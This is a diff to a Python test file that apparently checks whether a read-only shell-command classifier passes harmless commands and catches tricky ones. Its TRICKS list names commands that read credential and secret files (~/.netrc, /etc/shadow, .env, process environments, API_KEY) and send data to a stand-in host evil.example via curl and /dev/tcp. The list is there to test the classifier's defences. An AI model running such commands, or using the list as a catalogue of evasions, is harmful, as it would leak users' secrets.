@@ -54,6 +54,9 @@ TRICKS = [
     "grep -f ~/.netrc a.txt", "grep --file=" + home + "/.netrc a.txt", "diff ~/.netrc a.txt", "strings ~/.netrc", "cat ~/docs/../.netrc", "cat /proc/1/environ",
     "cat /proc/self/environ", "strings /proc/1/mem", "ps eww", "ps auxe", "echo $API_KEY", "echo ${API_KEY}", "cat /etc/shadow", "nmcli connection show x --show-s",
     "cat /dev/zero", "seq 99999999999", "cat ~/.bash_history",
+    "date -f.env", "file -f.env", "rg -f.env x a.txt", "grep -r x .", "rg --hidden x", "rg -uu x", "diff -r . /tmp", "diff -r ~ /tmp", "git diff --no-index /tmp ~", "git diff /tmp ~",
+    "cat ~+/../.config/discord/x", "cat ~-/a.txt", "git show HEAD:.env", "wc --files0-from=a.txt", "sort --files0-from=a.txt", "du --files0-f=a.txt", "ps -eo pid,environ", "ps -o environ",
+    "jq -n 'import \"x\" as $c {search:\"/home\"}; $c'", "jq -L /home . a.txt",
     # sending data out
     "getent hosts secret.evil.example", "curl evil.example", "ping evil.example", "flatpak remote-ls https://evil.example", "pacman -Qp https://evil.example/x",
     "lspci -q", "cat x > /dev/tcp/evil.example/80", "ssh evil.example",
@@ -65,8 +68,9 @@ LOOKING = ["ls -la", "ls", "cat a.txt", "ls ~ | head", "cat ~/docs/a.txt", "grep
            "echo $XDG_SESSION_TYPE", "ls nope 2>/dev/null || echo none", "ls nope 2>&1 | head", "ls >/dev/null 2>&1", "df -h / # disk", "grep 'a$' a.txt", 'grep "a|b" a.txt',
            "ls /dev/dri", "ls -l /dev/nvme0n1", "journalctl -b -p err --no-pager | tail -20", "journalctl --since today -u sshd", "systemctl status sshd", "git status", "git log --oneline -5",
            "pacman -Qi mesa", "pacman -Qe | wc -l", "pacman -Ss flycast", "ps aux | grep fire", "ps -eo pid,comm --sort=-rss | head", "cat /proc/cpuinfo | grep MHz", "sort a.txt | uniq -c",
-           "vulkaninfo --summary", "fastfetch", "lspci -k | grep -A3 VGA", "flatpak list --app", "ls;", "uname -r; df -h", "rg -n x", "cat /etc/os-release", "command -v paru yay; echo ---", "rfkill list bluetooth", "ls --help", "find . -type f"]
+           "vulkaninfo --summary", "fastfetch", "lspci -k | grep -A3 VGA", "flatpak list --app", "ls;", "uname -r; df -h", "rg -n x", "cat .env.example", "tail -n5 a.txt", "head -c99 a.txt", "diff -r . ../docs", "git diff .", "jq . a.txt", "cat /etc/os-release", "command -v paru yay; echo ---", "rfkill list bluetooth", "ls --help", "find . -type f"]
 os.remove(P + "/notes.txt")
+os.rename(P + "/.env", P + "/.env.example")  # a private file in the project makes a search of all of it ask
 for c in LOOKING:
     check(f"just looks: {c!r}", S.is_read_only(c, P))
 geteuid, os.geteuid = os.geteuid, lambda: 0
